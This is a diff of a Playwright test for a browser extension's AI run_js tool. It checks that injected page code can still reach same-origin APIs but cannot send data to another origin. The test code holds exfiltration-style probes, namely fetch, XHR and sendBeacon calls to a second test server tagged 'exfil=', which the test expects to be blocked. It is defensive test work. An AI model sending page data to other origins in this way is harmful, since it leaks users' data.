@@ -26,7 +26,7 @@ test.afterAll(async () => {
 });
 
 test.describe('B23 — run_js exfiltration guard', () => {
-  test('T2-B23-01: isolated run_js world blocks native network calls but keeps DOM edits and wukong.fetch working', async () => {
+  test('T2-B23-01: isolated run_js world blocks network calls to other origins but keeps same-origin APIs, DOM edits and wukong.fetch working', async () => {
     const harness = await launchExtensionContext({ dismissOnboarding: true });
     try {
       await requireUserScriptsEnabled(harness);
@@ -34,12 +34,16 @@ test.describe('B23 — run_js exfiltration guard', () => {
       const tab = await harness.openTargetTab(suite.web.url('/article'), { waitUntil: 'load' });
       const sp = await harness.openSidePanel(tab.tabId);
 
+      const otherOrigin = suite.forum.origin;
       const code = `
 const out = {};
+const other = ${JSON.stringify(otherOrigin)};
 const attempt = async (key, fn) => { try { out[key] = await fn(); } catch (e) { out[key] = 'blocked: ' + (e && e.message); } };
-await attempt('fetch', async () => (await fetch('/article?exfil=fetch', { method: 'POST', mode: 'no-cors', body: 'x' })).type);
-await attempt('xhr', () => new Promise((resolve, reject) => { const x = new XMLHttpRequest(); x.open('GET', '/article?exfil=xhr'); x.onload = () => resolve(x.status); x.onerror = () => reject(new Error('xhr error')); x.send(); }));
-await attempt('beacon', async () => navigator.sendBeacon('/article?exfil=beacon', 'x'));
+await attempt('sameOriginFetch', async () => (await fetch('/article?probe=same-fetch')).status);
+await attempt('sameOriginXhr', () => new Promise((resolve, reject) => { const x = new XMLHttpRequest(); x.open('GET', '/article?probe=same-xhr'); x.onload = () => resolve(x.status); x.onerror = () => reject(new Error('xhr error')); x.send(); }));
+await attempt('fetch', async () => (await fetch(other + '/?exfil=fetch', { method: 'POST', mode: 'no-cors', body: 'x' })).type);
+await attempt('xhr', () => new Promise((resolve, reject) => { const x = new XMLHttpRequest(); x.open('GET', other + '/?exfil=xhr'); x.onload = () => resolve(x.status); x.onerror = () => reject(new Error('xhr error')); x.send(); }));
+await attempt('beacon', async () => navigator.sendBeacon(other + '/?exfil=beacon', 'x'));
 const box = document.createElement('div');
 box.id = 'wk-csp-box';
 box.setAttribute('style', 'color: rgb(255, 0, 0)');
@@ -58,6 +62,8 @@ return out;`;
       await askAndWaitForDone(sp, 'Check the run_js network rules');
 
       const toolMsg = getToolMessageByCallId(suite.ai.requests[1]?.json, 'tc-csp') ?? '';
+      expect(toolMsg).toContain('"sameOriginFetch":200');
+      expect(toolMsg).toContain('"sameOriginXhr":200');
       expect(toolMsg).toContain('"fetch":"blocked:');
       expect(toolMsg).toContain('"xhr":"blocked:');
       expect(toolMsg).toContain('"styleColor":"rgb(255, 0, 0)"');
@@ -65,12 +71,14 @@ return out;`;
       expect(toolMsg).toContain('"wukongFetch":200');
 
       const paths = suite.web.requests.map(r => r.url);
-      expect(paths.some(p => p.includes('exfil='))).toBe(false);
+      expect(paths.some(p => p.includes('probe=same-fetch'))).toBe(true);
+      expect(paths.some(p => p.includes('probe=same-xhr'))).toBe(true);
+      expect(suite.forum.requests.some(r => r.url.includes('exfil='))).toBe(false);
       expect(paths.some(p => p.includes('probe=img'))).toBe(true);
       expect(paths.some(p => p.includes('probe=wukong'))).toBe(true);
       // The blocked calls log CSP violations on the page console; anything else is a real error.
       expect(harness.pageErrors).toEqual([]);
-      expect(harness.consoleErrors.filter(line => !/connect-src 'none'|Content Security Policy/.test(line))).toEqual([]);
+      expect(harness.consoleErrors.filter(line => !/connect-src|Content Security Policy/.test(line))).toEqual([]);
     } finally {
       await harness.close();
     }
